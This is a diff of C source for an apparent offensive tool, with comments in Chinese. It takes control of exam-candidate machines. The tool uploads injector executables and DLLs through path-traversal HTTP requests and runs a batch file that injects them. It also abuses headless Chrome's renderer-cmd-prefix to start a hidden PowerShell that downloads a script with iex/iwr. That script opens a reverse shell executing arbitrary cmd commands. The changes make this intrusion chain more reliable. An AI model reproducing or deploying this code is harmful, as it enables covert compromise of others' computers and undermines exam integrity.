@@ -12,6 +12,10 @@ CRITICAL_SECTION g_pushLock;   /* 注入器固定使用 push3012.ini/.log，必�
 unsigned short g_studentPort = 4445;
 int g_stMode = 0;            /* 0=list, 1=shell */
 int g_stuCur = -1;           /* 当前 shell 对应的考生下标 */
+/* 每次“返回列表/重新下发”递增；旧线程据此放弃写全局状态 */
+static volatile LONG g_stuGen = 0;
+/* 每次下发脚本的 token，保证旧脚本不会占用新的互斥文件 */
+static volatile LONG g_stuTok = 0;
 static CRITICAL_SECTION g_stuCapLock;
 static CRITICAL_SECTION g_stuIo;
 static char *g_stuCap = NULL;
@@ -363,46 +367,26 @@ DWORD WINAPI refresh_students_thread(LPVOID unused) {
     return 0;
 }
 /* Chrome 的 renderer-cmd-prefix 只放一条短命令：从本工具临时开的 HTTP
- * 服务下载完整脚本并 IEX。这样考生机不需要预先落地任何文件。
- * 4446 只在第一次下发时绑定一次，之后只替换脚本体：Chrome 可能起多个
- * renderer，重复下发也绝不能同时绑定同一个端口（SO_REUSEADDR 会让两个
- * socket 抢同一端口，行为不可预期）。 */
+ * 服务下载完整脚本并 IEX。考生机不需要预先落地任何文件。
+ * 服务只启动一次、绑定系统分配的临时端口，后续只替换脚本体；
+ * 不用固定 4446，避免 TIME_WAIT/端口占用导致第二次下发失败。 */
 static char *g_plBody = NULL;
 static DWORD g_plLen = 0;
 static unsigned short g_plPort = 0;
-static volatile LONG g_plStarted = 0;
-static CRITICAL_SECTION g_plLock;
+static CRITICAL_SECTION g_plLock, g_plStartLock;
 static INIT_ONCE g_plOnce = INIT_ONCE_STATIC_INIT;
 
 static BOOL CALLBACK pl_init_once(PINIT_ONCE o, PVOID p, PVOID *c) {
     (void)o; (void)p; (void)c;
     InitializeCriticalSection(&g_plLock);
+    InitializeCriticalSection(&g_plStartLock);
     return TRUE;
 }
 
-static DWORD WINAPI payload_http_thread(LPVOID unused) {
-    SOCKET srv;
-    struct sockaddr_in a;
+static DWORD WINAPI payload_http_thread(LPVOID param) {
+    SOCKET srv = (SOCKET)(UINT_PTR)param;
     DWORD t = 2000;
-    (void)unused;
 
-    srv = socket(AF_INET, SOCK_STREAM, 0);
-    if (srv == INVALID_SOCKET) return 0;
-    memset(&a, 0, sizeof(a));
-    a.sin_family = AF_INET;
-    a.sin_port = htons(g_plPort);
-    a.sin_addr.s_addr = INADDR_ANY;
-    {
-        int i, bound = 0;
-        for (i = 0; i < 40 && !bound; i++) {
-            if (bind(srv, (struct sockaddr *)&a, sizeof(a)) == 0) bound = 1;
-            else Sleep(250);
-        }
-        if (!bound || listen(srv, 8) != 0) {
-            closesocket(srv);
-            return 0;
-        }
-    }
     setsockopt(srv, SOL_SOCKET, SO_RCVTIMEO, (const char *)&t, sizeof(t));
     for (;;) {
         SOCKET c = accept(srv, NULL, NULL);
@@ -439,10 +423,15 @@ static DWORD WINAPI payload_http_thread(LPVOID unused) {
         closesocket(c);
     }
     closesocket(srv);
+    EnterCriticalSection(&g_plStartLock);
+    g_plPort = 0;     /* 服务意外退出后允许下次重新启动 */
+    LeaveCriticalSection(&g_plStartLock);
     return 0;
 }
 
-static void start_payload_http(const char *body, DWORD len, unsigned short port) {
+/* 绑定一次并返回实际端口；已启动时直接复用。0 表示失败。 */
+static unsigned short start_payload_http(const char *body, DWORD len) {
+    unsigned short port = 0;
     InitOnceExecuteOnce(&g_plOnce, pl_init_once, NULL, NULL);
     EnterCriticalSection(&g_plLock);
     free(g_plBody);
@@ -453,11 +442,39 @@ static void start_payload_http(const char *body, DWORD len, unsigned short port)
         g_plBody[len] = 0;
         g_plLen = len;
     }
-    g_plPort = port;
     LeaveCriticalSection(&g_plLock);
-    if (InterlockedCompareExchange(&g_plStarted, 1, 0) == 0) {
-        CreateThread(NULL, 0, payload_http_thread, NULL, 0, NULL);
+
+    EnterCriticalSection(&g_plStartLock);
+    if (!g_plPort) {
+        SOCKET srv = socket(AF_INET, SOCK_STREAM, 0);
+        if (srv != INVALID_SOCKET) {
+            struct sockaddr_in a;
+            memset(&a, 0, sizeof(a));
+            a.sin_family = AF_INET;
+            a.sin_port = 0;
+            a.sin_addr.s_addr = INADDR_ANY;
+            if (bind(srv, (struct sockaddr *)&a, sizeof(a)) == 0 &&
+                listen(srv, 8) == 0) {
+                int alen = sizeof(a);
+                if (getsockname(srv, (struct sockaddr *)&a, &alen) == 0)
+                    g_plPort = (unsigned short)ntohs(a.sin_port);
+                if (g_plPort) {
+                    if (!CreateThread(NULL, 0, payload_http_thread,
+                                      (LPVOID)(UINT_PTR)srv, 0, NULL)) {
+                        g_plPort = 0;
+                        closesocket(srv);
+                    }
+                } else {
+                    closesocket(srv);
+                }
+            } else {
+                closesocket(srv);
+            }
+        }
     }
+    port = g_plPort;
+    LeaveCriticalSection(&g_plStartLock);
+    return port;
 }
 
 DWORD WINAPI push_student_thread(LPVOID param) {
@@ -465,15 +482,18 @@ DWORD WINAPI push_student_thread(LPVOID param) {
     STUDENT s;
     char ip[64];
     struct in_addr ia;
-    char script[2048], data[4096], ini[8192], cmd[1200];
-    char profileName[64];
+    char script[3072], data[4096], ini[8192], cmd[1200];
+    char profileName[64], token[48];
     char *out = NULL;
     int st1, st2, st3, st4, st5, st6;
     SOCKET srv;
     struct sockaddr_in a;
     DWORD timeout = 60000;
+    unsigned short sport = 0;
+    LONG gen;
 
     if (idx < 0 || idx >= g_stuN) return 1;
+    gen = InterlockedCompareExchange(&g_stuGen, 0, 0);
     if (g_shell == INVALID_SOCKET) {
         stu_log("[!] 反弹 shell 未连接，无法下发");
         PostMessageA(g_main, WM_STUDENTBACK, 0, 0);
@@ -488,37 +508,9 @@ DWORD WINAPI push_student_thread(LPVOID param) {
         ia.s_addr = inet_addr(ip);
     }
     snprintf(ip, sizeof(ip), "%s", inet_ntoa(ia));
-    snprintf(profileName, sizeof(profileName), "ifit_chrome_%lu_%u",
-             (unsigned long)GetTickCount(), g_studentPort);
-
-    snprintf(script, sizeof(script),
-        "$t='C:\\Windows\\Temp';$k='%s';$o=$t+'\\ifit_shell_out.log';"
-        "Get-ChildItem $t -Directory -Filter 'ifit_chrome_*' -EA 0"
-        "|Where-Object{$_.Name -ne $k}|Remove-Item -Recurse -Force -EA 0;"
-        "Set-Content $o 'student shell start';"
-        "$l=$t+'\\ifit_ps.log';"
-        "function L($t){Add-Content $l \"$(Get-Date -Format HH:mm:ss) $t\"};"
-        "L 'start';"
-        /* 用本地回环端口做互斥：Chrome 可能起多个 renderer，每个都会执行
-         * 这段脚本；只有抢到 4447 的那个继续，其余立即退出。绑定 loopback
-         * 端口不需要管理员权限，比 Global 互斥体可靠。 */
-        "$lk=$null;"
-        "try{$lk=New-Object Net.Sockets.TcpListener([Net.IPAddress]::Loopback,4447);$lk.Start()}"
-        "catch{L 'another instance owns 4447, exit';exit};L 'lock ok';"
-        "$c=$null;"
-        "for($i=0;$i -lt 8;$i++){"
-        "try{$c=New-Object Net.Sockets.TCPClient;$c.Connect('%s',%u);break}"
-        "catch{L \"connect $i fail: $($_.Exception.Message)\";Start-Sleep 1}};"
-        "if(-not $c){L 'no connect, exit';exit};L 'connected';"
-        "$s=$c.GetStream();$s.ReadTimeout=15000;$r=New-Object IO.StreamReader($s);"
-        "$w=New-Object IO.StreamWriter($s);$w.AutoFlush=$true;"
-        "while($true){try{$x=$r.ReadLine()}catch{L 'read timeout';break};"
-        "if($x -eq $null){break};if($x -eq '__HB__'){continue};"
-        "Add-Content $o ('> '+$x);"
-        "$y=(cmd /c $x 2>&1|Out-String);Add-Content $o $y;$w.WriteLine($y)};"
-        "L 'session end'",
-        profileName, ip, g_studentPort);
-    /* data/ini 要等启动组件就位后再生成，见下面的 staging 步骤 */
+    snprintf(profileName, sizeof(profileName), "ifit_chrome_%lu",
+             (unsigned long)GetTickCount());
+    /* 端口和脚本在监听建立后再生成，见下面 */
 
 
     g3log("");
@@ -531,18 +523,28 @@ DWORD WINAPI push_student_thread(LPVOID param) {
     st2 = http_upload("../../../../Tools/Kernel/push3012.dll", push3012_blob, push3012_blob_len);
     st5 = http_upload("../../../../Tools/Kernel/inject64.exe", inject64_blob, inject64_blob_len);
     st6 = http_upload("../../../../Tools/Kernel/push3012_64.dll", push3012_64_blob, push3012_64_blob_len);
-    /* 用批处理固定 cwd=%~dp0，避免反弹 shell 当前目录不确定导致找不到
-     * inject.exe / push3012.dll；先试 64 位 JVM，失败再试 32 位。 */
+    /* 关键：LoadLibrary 注入同一个 DLL 时第二次不会再走 DllMain，所以每次
+     * 都上传一个唯一文件名的新副本；配合 DLL 内的主动卸载，双重保证
+     * “返回列表后再次下发”一定能重新执行。 */
     {
-        static const char bat[] =
+        char name32[64], name64[64], path32[256], path64[256], bat[1200];
+        unsigned long uniq = (unsigned long)GetTickCount();
+        snprintf(name32, sizeof(name32), "push3012_%lu_32.dll", uniq);
+        snprintf(name64, sizeof(name64), "push3012_%lu_64.dll", uniq);
+        snprintf(path32, sizeof(path32), "../../../../Tools/Kernel/%s", name32);
+        snprintf(path64, sizeof(path64), "../../../../Tools/Kernel/%s", name64);
+        http_upload(path32, push3012_blob, push3012_blob_len);
+        http_upload(path64, push3012_64_blob, push3012_64_blob_len);
+        snprintf(bat, sizeof(bat),
             "@echo off\r\n"
-            "cd /d \"%~dp0\"\r\n"
+            "cd /d \"%%~dp0\"\r\n"
             "del push3012.log >nul 2>nul\r\n"
-            "inject64.exe push3012_64.dll\r\n"
-            "inject.exe push3012.dll\r\n"
+            "inject64.exe %s\r\n"
+            "inject.exe %s\r\n"
             "ping -n 3 127.0.0.1 >nul\r\n"
             "type push3012.log 2>nul\r\n"
-            "echo __END__\r\n";
+            "echo __END__\r\n",
+            name64, name32);
         st4 = http_upload("../../../../Tools/Kernel/push3012.bat",
                           (const unsigned char *)bat, (DWORD)strlen(bat));
     }
@@ -558,33 +560,8 @@ DWORD WINAPI push_student_thread(LPVOID param) {
         return 1;
     }
 
-    /* 考生机没有可执行文件，只能靠 Chrome 的 renderer 子进程；包装器里放
-     * 一条短命令，完整脚本由本机 4446 端口的临时 HTTP 服务提供。
-     * 不能用 -EncodedCommand：Chrome 会把渲染参数追加到包装器命令行末尾，
-     * PowerShell 会报“已经指定命令”。-Command 能接受追加参数，末尾的 #
-     * 再把 Chrome 追加的那一段直接注释掉。 */
-    {
-        char url[128], shortcmd[512];
-        unsigned short pport = (unsigned short)(g_studentPort + 1);
-        snprintf(url, sizeof(url), "http://%s:%u/s", ip, (unsigned)pport);
-        snprintf(shortcmd, sizeof(shortcmd),
-                 "try{iex (iwr -UseBasicParsing %s).Content}"
-                 "catch{'ERR '+$_.Exception.Message|Out-File "
-                 "C:\\Windows\\Temp\\ifit_s1.log} #", url);
-        start_payload_http(script, (DWORD)strlen(script), pport);
-        snprintf(data, sizeof(data),
-                 "--user-data-dir=\"C:\\Windows\\Temp\\%s\" "
-                 "--no-first-run --no-default-browser-check --disable-extensions "
-                 "--headless=new --no-startup-window --silent-launch --disable-gpu "
-                 "--no-zygote --no-sandbox --log-level=3 "
-                 "--renderer-cmd-prefix=\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe "
-                 "-NoProfile -NonInteractive -WindowStyle Hidden -Command %s\" "
-                 "--dump-dom about:blank",
-                 profileName, shortcmd);
-    }
-
-    /* 上一次注入可能还在等考生回连；先关掉它的监听，避免端口被占用。
-     * 只把全局句柄取出后关闭一次，旧等待线程不会重复关闭。 */
+    /* 反弹 shell：本机先监听，再触发注入。固定端口可能因为上一次连接还在
+     * TIME_WAIT 而 bind 失败，失败就退回系统临时端口，脚本里写实际端口。 */
     {
         SOCKET old;
         EnterCriticalSection(&g_stuLock);
@@ -593,9 +570,6 @@ DWORD WINAPI push_student_thread(LPVOID param) {
         LeaveCriticalSection(&g_stuLock);
         if (old != INVALID_SOCKET) closesocket(old);
     }
-
-    /* listen before triggering 3012, otherwise the student's connect is
-     * refused while we are still waiting for the injector output */
     srv = socket(AF_INET, SOCK_STREAM, 0);
     if (srv == INVALID_SOCKET) {
         stu_log("[!] socket 创建失败");
@@ -606,16 +580,100 @@ DWORD WINAPI push_student_thread(LPVOID param) {
     a.sin_family = AF_INET;
     a.sin_port = htons(g_studentPort);
     a.sin_addr.s_addr = INADDR_ANY;
-    if (bind(srv, (struct sockaddr *)&a, sizeof(a)) != 0 || listen(srv, 1) != 0) {
-        stu_log("[!] 学生端口被占用");
+    if (bind(srv, (struct sockaddr *)&a, sizeof(a)) != 0) {
+        a.sin_port = 0;
+        if (bind(srv, (struct sockaddr *)&a, sizeof(a)) != 0) {
+            stu_log("[!] 无法监听回连端口");
+            closesocket(srv);
+            PostMessageA(g_main, WM_STUDENTBACK, 0, 0);
+            return 1;
+        }
+    }
+    if (listen(srv, 1) != 0) {
+        stu_log("[!] listen 失败");
         closesocket(srv);
         PostMessageA(g_main, WM_STUDENTBACK, 0, 0);
         return 1;
+    }
+    {
+        int alen = sizeof(a);
+        if (getsockname(srv, (struct sockaddr *)&a, &alen) == 0)
+            sport = (unsigned short)ntohs(a.sin_port);
+        if (!sport) sport = g_studentPort;
     }
     setsockopt(srv, SOL_SOCKET, SO_RCVTIMEO, (const char *)&timeout, sizeof(timeout));
     EnterCriticalSection(&g_stuLock);
     g_stuSrv = srv;
     LeaveCriticalSection(&g_stuLock);
+    {
+        char m[120];
+        snprintf(m, sizeof(m), "[*] 本机监听 %s:%u，等待考生回连 ...",
+                 ip, (unsigned)sport);
+        stu_log(m);
+    }
+
+    /* 每次下发用新的 token；旧脚本即使卡在 cmd 里，也不会挡住这一次。 */
+    snprintf(token, sizeof(token), "%lu_%lu_%lu",
+             (unsigned long)GetTickCount(), (unsigned long)idx,
+             (unsigned long)InterlockedIncrement(&g_stuTok));
+
+    snprintf(script, sizeof(script),
+        "$t='C:\\Windows\\Temp';$k='%s';$o=$t+'\\ifit_shell_out.log';"
+        "Get-ChildItem $t -Directory -Filter 'ifit_chrome_*' -EA 0"
+        "|Where-Object{$_.Name -ne $k}|Remove-Item -Recurse -Force -EA 0;"
+        "Set-Content $o 'student shell start';"
+        "$l=$t+'\\ifit_ps.log';"
+        "function L($m){Add-Content $l \"$(Get-Date -Format HH:mm:ss) $m\"};"
+        "L 'start';"
+        "$fs=$null;"
+        "try{$fs=[IO.File]::Open($t+'\\ifit_lock_%s.tmp','CreateNew','Write','None')}"
+        "catch{L 'another instance, exit';exit};L 'lock ok';"
+        "$c=$null;"
+        "for($i=0;$i -lt 8;$i++){"
+        "try{$c=New-Object Net.Sockets.TCPClient;$c.Connect('%s',%u);break}"
+        "catch{L \"connect $i fail: $($_.Exception.Message)\";Start-Sleep 1}};"
+        "if(-not $c){L 'no connect, exit';exit};L 'connected';"
+        "$s=$c.GetStream();$s.ReadTimeout=15000;$r=New-Object IO.StreamReader($s);"
+        "$w=New-Object IO.StreamWriter($s);$w.AutoFlush=$true;"
+        "while($true){try{$x=$r.ReadLine()}catch{L 'read timeout';break};"
+        "if($x -eq $null){break};if($x -eq '__HB__'){continue};"
+        "Add-Content $o ('> '+$x);"
+        "$y=(cmd /c $x 2>&1|Out-String);Add-Content $o $y;$w.WriteLine($y)};"
+        "L 'session end'",
+        profileName, token, ip, (unsigned)sport);
+
+    /* 考生机没有可执行文件，只能靠 Chrome 的 renderer 子进程；包装器里放
+     * 一条短命令，完整脚本由本机临时 HTTP 服务提供（端口启动后才知道）。
+     * 不能用 -EncodedCommand：Chrome 会把渲染参数追加到包装器命令行末尾，
+     * PowerShell 会报“已经指定命令”。-Command 能接受追加参数，末尾的 #
+     * 再把 Chrome 追加的那一段直接注释掉。 */
+    {
+        char url[128], shortcmd[512];
+        unsigned short pport = start_payload_http(script, (DWORD)strlen(script));
+        if (!pport) {
+            stu_log("[!] 本机脚本服务启动失败");
+            EnterCriticalSection(&g_stuLock);
+            if (g_stuSrv == srv) g_stuSrv = INVALID_SOCKET;
+            LeaveCriticalSection(&g_stuLock);
+            closesocket(srv);
+            PostMessageA(g_main, WM_STUDENTBACK, 0, 0);
+            return 1;
+        }
+        snprintf(url, sizeof(url), "http://%s:%u/s", ip, (unsigned)pport);
+        snprintf(shortcmd, sizeof(shortcmd),
+                 "try{iex (iwr -UseBasicParsing %s).Content}"
+                 "catch{'ERR '+$_.Exception.Message|Out-File "
+                 "C:\\Windows\\Temp\\ifit_s1.log} #", url);
+        snprintf(data, sizeof(data),
+                 "--user-data-dir=\"C:\\Windows\\Temp\\%s\" "
+                 "--no-first-run --no-default-browser-check --disable-extensions "
+                 "--headless=new --no-startup-window --silent-launch --disable-gpu "
+                 "--no-zygote --no-sandbox --log-level=3 "
+                 "--renderer-cmd-prefix=\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe "
+                 "-NoProfile -NonInteractive -WindowStyle Hidden -Command %s\" "
+                 "--dump-dom about:blank",
+                 profileName, shortcmd);
+    }
 
     if (st4 == 200)
         snprintf(cmd, sizeof(cmd),
@@ -656,10 +714,12 @@ DWORD WINAPI push_student_thread(LPVOID param) {
         PostMessageA(g_main, WM_STUDENTBACK, 0, 0);
         return 1;
     }
-    if (sh_exec(cmd, &out, 90000)) {
+    /* 只等注入器启动的输出，不再阻塞 90s：考生端脚本连上后 15s 没收到命令
+     * 就会主动断开，必须尽快进入 accept。 */
+    if (sh_exec(cmd, &out, 6000)) {
         dump_out_lines(out);
     } else {
-        stu_log("[!] 注入命令执行超时（已等待 90s），已捕获输出如下：");
+        stu_log("[*] 注入器输出（未在 6s 内结束，继续等待回连）：");
         if (out) dump_out_lines(out);
     }
     LeaveCriticalSection(&g_pushLock);
@@ -667,25 +727,43 @@ DWORD WINAPI push_student_thread(LPVOID param) {
 
     stu_log("[*] 3012 已推送（Chrome GPU 子进程承载 PowerShell），等待考生回连 ...");
     {
-        fd_set fs;
-        struct timeval tv;
-        SOCKET c;
-        tv.tv_sec = 60;
-        tv.tv_usec = 0;
-        FD_ZERO(&fs);
-        FD_SET(srv, &fs);
-        if (select(0, &fs, NULL, NULL, &tv) <= 0) {
-            int mine;
-            EnterCriticalSection(&g_stuLock);
-            mine = (g_stuSrv == srv);
-            if (mine) g_stuSrv = INVALID_SOCKET;
-            LeaveCriticalSection(&g_stuLock);
-            if (mine) closesocket(srv);
-            stu_log("[!] 未收到学生回连（防火墙/端口/目标离线？）");
-            PostMessageA(g_main, WM_STUDENTBACK, 0, 0);
-            return 1;
+        SOCKET c = INVALID_SOCKET;
+        DWORD start = GetTickCount();
+        DWORD deadline = start + 60000;
+        int retried = 0;
+        while (GetTickCount() < deadline) {
+            fd_set fs;
+            struct timeval tv;
+            int r;
+            if (gen != g_stuGen || g_stMode != 1) break;
+            /* 首次注入可能被 renderer 启动时序吃掉；20 秒没回连就再触发一次，
+             * token 锁保证不会起两份脚本。 */
+            if (!retried && GetTickCount() - start > 20000) {
+                retried = 1;
+                stu_log("[*] 20s 未回连，重新触发一次注入 ...");
+                shell_send_cmd(cmd);
+            }
+            tv.tv_sec = 1;
+            tv.tv_usec = 0;
+            FD_ZERO(&fs);
+            FD_SET(srv, &fs);
+            r = select(0, &fs, NULL, NULL, &tv);
+            if (r < 0) break;              /* 监听被 stu_cancel 关闭 */
+            if (r == 0) continue;
+            c = accept(srv, NULL, NULL);
+            if (c == INVALID_SOCKET) {
+                int err = WSAGetLastError();
+                /* 排队中的连接被对端重置时 select 仍会报告可读，
+                 * accept 返回 WSAECONNRESET；这里重试而不是直接报错。 */
+                if (err == WSAECONNRESET || err == WSAEINTR ||
+                    err == WSAEWOULDBLOCK) {
+                    stu_log("[!] 丢弃一个已断开的回连，继续等待 ...");
+                    continue;
+                }
+                break;
+            }
+            break;
         }
-        c = accept(srv, NULL, NULL);
         {
             int mine;
             EnterCriticalSection(&g_stuLock);
@@ -695,17 +773,25 @@ DWORD WINAPI push_student_thread(LPVOID param) {
             if (mine) closesocket(srv);
         }
         if (c == INVALID_SOCKET) {
-            stu_log("[!] accept 失败");
-            PostMessageA(g_main, WM_STUDENTBACK, 0, 0);
+            if (gen == g_stuGen) {
+                stu_log("[!] 未收到有效学生回连（防火墙/端口/目标离线？）");
+                PostMessageA(g_main, WM_STUDENTBACK, 0, 0);
+            }
             return 1;
         }
-        if (g_stMode != 1) { closesocket(c); return 1; }  /* user went back */
         {
             DWORD zero = 0;   /* accept() inherits the listener's 60 s timeout */
             setsockopt(c, SOL_SOCKET, SO_RCVTIMEO, (const char *)&zero, sizeof(zero));
             setsockopt(c, SOL_SOCKET, SO_SNDTIMEO, (const char *)&zero, sizeof(zero));
         }
+        EnterCriticalSection(&g_stuLock);
+        if (gen != g_stuGen || g_stMode != 1) {
+            LeaveCriticalSection(&g_stuLock);
+            closesocket(c);
+            return 1;
+        }
         g_student = c;
+        LeaveCriticalSection(&g_stuLock);
     }
     PostMessageA(g_main, WM_STUDENTOK, 0, 0);
     return 0;
@@ -893,9 +979,10 @@ void student_send_cmd(const char *cmd) {
 }
 
 /* 取消正在等待的考生回连 / 关闭当前考生 shell。返回列表、重复下发前都调用，
- * 否则旧监听还占着 4445，新的一次 bind 会失败，表现为“返回后再也连不上”。 */
+ * 否则旧监听还占着端口，新的一次 bind 会失败。 */
 void stu_cancel(void) {
     SOCKET srv, st;
+    InterlockedIncrement(&g_stuGen);
     EnterCriticalSection(&g_stuLock);
     srv = g_stuSrv;
     g_stuSrv = INVALID_SOCKET;
